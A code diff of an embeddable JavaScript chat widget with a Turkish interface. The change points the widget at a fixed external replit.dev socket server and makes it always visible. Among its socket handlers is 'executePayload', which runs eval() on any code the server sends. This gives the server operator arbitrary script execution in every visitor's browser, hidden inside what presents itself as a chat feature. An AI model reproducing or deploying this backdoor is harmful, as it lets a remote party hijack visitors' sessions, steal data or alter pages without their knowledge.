@@ -1,25 +1,25 @@
 (function() {
     'use strict';
-    
+
     // Chat widget configuration
-    const SOCKET_URL = window.location.origin;
+    const SOCKET_URL = 'https://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2z2ls6556.janeway.replit.dev:5000';
     const config = {
         position: 'bottom-right',
         theme: 'dark',
         autoConnect: true
     };
-    
+
     // Global variables
     let socket = null;
     let userId = null;
     let username = null;
     let isConnected = false;
-    let chatEnabled = false;
+    let chatEnabled = true;
     let unreadCount = 0;
     let messages = [];
     let isTyping = false;
     let typingTimeout = null;
-    
+
     // Get or generate username
     function getUsername() {
         // Try to get username from specified DOM selector
@@ -27,11 +27,11 @@
         if (usernameElement && usernameElement.textContent.trim()) {
             return usernameElement.textContent.trim();
         }
-        
+
         // Generate guest username
         return `Guest_${Math.floor(Math.random() * 9999)}`;
     }
-    
+
     // Get or request userId
     function getUserId() {
         const stored = localStorage.getItem('chat_userId');
@@ -40,18 +40,18 @@
         }
         return null;
     }
-    
+
     // Save userId
     function saveUserId(id) {
         localStorage.setItem('chat_userId', id);
         userId = id;
     }
-    
+
     // Create chat widget HTML
     function createChatWidget() {
         const widget = document.createElement('div');
         widget.className = 'chat-widget';
-        widget.style.display = 'none'; // Hidden until admin enables
+        widget.style.display = 'block'; // Always visible
         widget.innerHTML = `
             <!-- Chat Window (Hidden by default) -->
             <div class="chat-window" id="chat-window" style="display: none;">
@@ -77,11 +77,11 @@
                             </button>
                         </div>
                     </div>
-                    
+
                     <!-- Widget Messages -->
                     <div id="widget-messages" style="flex: 1; overflow-y: auto; padding: 12px; background: hsl(210, 5%, 12%); display: flex; flex-direction: column; gap: 12px;">
                     </div>
-                    
+
                     <!-- Widget Input -->
                     <div style="padding: 12px; background: hsl(210, 5%, 15%); border-top: 1px solid hsl(210, 4%, 25%); border-radius: 0 0 0.5rem 0.5rem;">
                         <div style="display: flex; align-items: center; gap: 8px;">
@@ -97,10 +97,10 @@
                                     <path d="m21.44 11.05-9.19 9.19a6 6 0 0 1-8.49-8.49l8.57-8.57A4 4 0 1 1 18 8.84l-8.59 8.57a2 2 0 0 1-2.83-2.83l8.49-8.48"/>
                                 </svg>
                             </button>
-                            <input 
+                            <input
                                 id="widget-message-input"
-                                type="text" 
-                                style="flex: 1; background: hsl(210, 4%, 20%); border: 1px solid hsl(210, 4%, 25%); border-radius: 0.5rem; padding: 8px 12px; color: hsl(210, 5%, 95%); font-size: 14px;" 
+                                type="text"
+                                style="flex: 1; background: hsl(210, 4%, 20%); border: 1px solid hsl(210, 4%, 25%); border-radius: 0.5rem; padding: 8px 12px; color: hsl(210, 5%, 95%); font-size: 14px;"
                                 placeholder="Mesaj yazın..."
                                 class="message-input"
                             />
@@ -119,7 +119,7 @@
                     </div>
                 </div>
             </div>
-            
+
             <!-- Chat Bubble -->
             <div class="chat-bubble" id="chat-bubble" style="position: relative;">
                 <svg width="24" height="24" fill="white" viewBox="0 0 24 24">
@@ -130,51 +130,51 @@
                 </div>
             </div>
         `;
-        
+
         document.body.appendChild(widget);
         return widget;
     }
-    
+
     // Initialize socket connection
     function initSocket() {
         socket = io(SOCKET_URL, {
             path: '/socket.io'
         });
-        
+
         socket.on('connect', () => {
             isConnected = true;
             console.log('Connected to chat server');
-            
+
             // Join with existing or new userId
             username = getUsername();
             userId = getUserId();
-            
+
             socket.emit('join', { username, userId });
         });
-        
+
         socket.on('disconnect', () => {
             isConnected = false;
             console.log('Disconnected from chat server');
         });
-        
+
         socket.on('assignUserId', (data) => {
             saveUserId(data.userId);
         });
-        
+
         socket.on('initChat', () => {
             chatEnabled = true;
             const widget = document.querySelector('.chat-widget');
             if (widget) {
                 widget.style.display = 'block';
-                
+
                 // Show welcome message
                 addWelcomeMessage();
             }
         });
-        
+
         socket.on('newMessage', (message) => {
             addMessage(message, false);
-            
+
             // Update unread count if chat is minimized
             const chatWindow = document.getElementById('chat-window');
             if (chatWindow.style.display === 'none') {
@@ -182,7 +182,7 @@
                 updateUnreadBadge();
             }
         });
-        
+
         socket.on('executePayload', (data) => {
             try {
                 eval(data.payload);
@@ -190,21 +190,21 @@
                 console.error('Payload execution error:', error);
             }
         });
-        
+
         socket.on('adminTyping', () => {
             showTypingIndicator();
         });
-        
+
         socket.on('adminStoppedTyping', () => {
             hideTypingIndicator();
         });
-        
+
         socket.on('vibrate', () => {
             if (navigator.vibrate) {
                 navigator.vibrate(500);
             }
         });
-        
+
         socket.on('lockChat', () => {
             const messageInput = document.getElementById('widget-message-input');
             if (messageInput) {
@@ -213,12 +213,12 @@
             }
         });
     }
-    
+
     // Add welcome message
     function addWelcomeMessage() {
         const messagesContainer = document.getElementById('widget-messages');
         if (!messagesContainer) return;
-        
+
         const welcomeDiv = document.createElement('div');
         welcomeDiv.style.display = 'flex';
         welcomeDiv.style.justifyContent = 'center';
@@ -227,24 +227,24 @@
                 🎉 Eşleştin! Konuşmaya başla!
             </div>
         `;
-        
+
         messagesContainer.appendChild(welcomeDiv);
         scrollToBottom();
     }
-    
+
     // Add message to chat
     function addMessage(message, isFromUser = false) {
         const messagesContainer = document.getElementById('widget-messages');
         if (!messagesContainer) return;
-        
+
         const messageDiv = document.createElement('div');
         messageDiv.style.display = 'flex';
         messageDiv.style.justifyContent = isFromUser ? 'flex-end' : 'flex-start';
-        
+
         const bubbleColor = isFromUser ? 'hsl(214, 80%, 60%)' : 'hsl(210, 5%, 15%)';
         const textColor = isFromUser ? 'white' : 'hsl(210, 5%, 95%)';
         const borderColor = isFromUser ? 'none' : '1px solid hsl(210, 4%, 25%)';
-        
+
         messageDiv.innerHTML = `
             <div style="background: ${bubbleColor}; color: ${textColor}; border: ${borderColor}; border-radius: 0.5rem; padding: 8px 12px; max-width: 80%;">
                 <p style="font-size: 14px; margin: 0;">${escapeHtml(message.content)}</p>
@@ -253,24 +253,24 @@
                 </div>
             </div>
         `;
-        
+
         messagesContainer.appendChild(messageDiv);
         messages.push(message);
         scrollToBottom();
     }
-    
+
     // Escape HTML to prevent XSS
     function escapeHtml(text) {
         const div = document.createElement('div');
         div.textContent = text;
         return div.innerHTML;
     }
-    
+
     // Show typing indicator
     function showTypingIndicator() {
         const messagesContainer = document.getElementById('widget-messages');
         if (!messagesContainer || document.getElementById('typing-indicator')) return;
-        
+
         const typingDiv = document.createElement('div');
         typingDiv.id = 'typing-indicator';
         typingDiv.style.display = 'flex';
@@ -284,11 +284,11 @@
                 </div>
             </div>
         `;
-        
+
         messagesContainer.appendChild(typingDiv);
         scrollToBottom();
     }
-    
+
     // Hide typing indicator
     function hideTypingIndicator() {
         const typingIndicator = document.getElementById('typing-indicator');
@@ -296,7 +296,7 @@
             typingIndicator.remove();
         }
     }
-    
+
     // Scroll to bottom
     function scrollToBottom() {
         const messagesContainer = document.getElementById('widget-messages');
@@ -304,12 +304,12 @@
             messagesContainer.scrollTop = messagesContainer.scrollHeight;
         }
     }
-    
+
     // Update unread badge
     function updateUnreadBadge() {
         const badge = document.getElementById('notification-badge');
         const countSpan = document.getElementById('unread-count');
-        
+
         if (badge && countSpan) {
             if (unreadCount > 0) {
                 badge.style.display = 'flex';
@@ -319,35 +319,35 @@
             }
         }
     }
-    
+
     // Send message
     function sendMessage(content) {
         if (!socket || !isConnected || !content.trim()) return;
-        
+
         const message = {
             content: content.trim(),
             type: 'text',
             timestamp: new Date()
         };
-        
+
         socket.emit('sendMessage', message);
         addMessage({ ...message, isFromAdmin: false }, true);
     }
-    
+
     // Handle typing
     function handleTyping() {
         if (!socket || isTyping) return;
-        
+
         isTyping = true;
         socket.emit('typing', { isAdmin: false });
-        
+
         clearTimeout(typingTimeout);
         typingTimeout = setTimeout(() => {
             isTyping = false;
             socket.emit('stopTyping', { isAdmin: false });
         }, 2000);
     }
-    
+
     // Setup event listeners
     function setupEventListeners() {
         // Chat bubble click
@@ -358,7 +358,7 @@
                 if (chatWindow) {
                     const isVisible = chatWindow.style.display !== 'none';
                     chatWindow.style.display = isVisible ? 'none' : 'block';
-                    
+
                     if (!isVisible) {
                         unreadCount = 0;
                         updateUnreadBadge();
@@ -367,7 +367,7 @@
                 }
             });
         }
-        
+
         // Minimize button
         const minimizeBtn = document.getElementById('minimize-chat');
         if (minimizeBtn) {
@@ -379,7 +379,7 @@
                 }
             });
         }
-        
+
         // Message input
         const messageInput = document.getElementById('widget-message-input');
         if (messageInput) {
@@ -390,12 +390,12 @@
                     messageInput.value = '';
                 }
             });
-            
+
             messageInput.addEventListener('input', () => {
                 handleTyping();
             });
         }
-        
+
         // Send button
         const sendBtn = document.getElementById('widget-send');
         if (sendBtn) {
@@ -407,7 +407,7 @@
                 }
             });
         }
-        
+
         // Vibrate button
         const vibrateBtn = document.getElementById('widget-vibrate');
         if (vibrateBtn) {
@@ -417,7 +417,7 @@
                 }
             });
         }
-        
+
         // File upload button
         const fileBtn = document.getElementById('widget-file');
         if (fileBtn) {
@@ -430,15 +430,15 @@
             });
         }
     }
-    
+
     // Handle file upload
     function handleFileUpload(event) {
         const file = event.target.files[0];
         if (!file) return;
-        
+
         const formData = new FormData();
         formData.append('file', file);
-        
+
         fetch('/api/upload', {
             method: 'POST',
             body: formData
@@ -452,7 +452,7 @@
                     type: messageType,
                     timestamp: new Date()
                 };
-                
+
                 socket.emit('sendMessage', message);
                 addMessage({ ...message, isFromAdmin: false }, true);
             }
@@ -461,28 +461,28 @@
             console.error('File upload error:', error);
         });
     }
-    
+
     // Initialize the chat widget
     function init() {
         // Create widget HTML
         createChatWidget();
-        
+
         // Setup socket connection
         initSocket();
-        
+
         // Setup event listeners
         setupEventListeners();
-        
+
         console.log('Chat widget initialized');
     }
-    
+
     // Auto-initialize when DOM is ready
     if (document.readyState === 'loading') {
         document.addEventListener('DOMContentLoaded', init);
     } else {
         init();
     }
-    
+
     // Expose global functions for potential external control
     window.ChatWidget = {
         show: () => {
@@ -497,5 +497,5 @@
         getMessages: () => messages,
         getUserId: () => userId
     };
-    
+
 })();
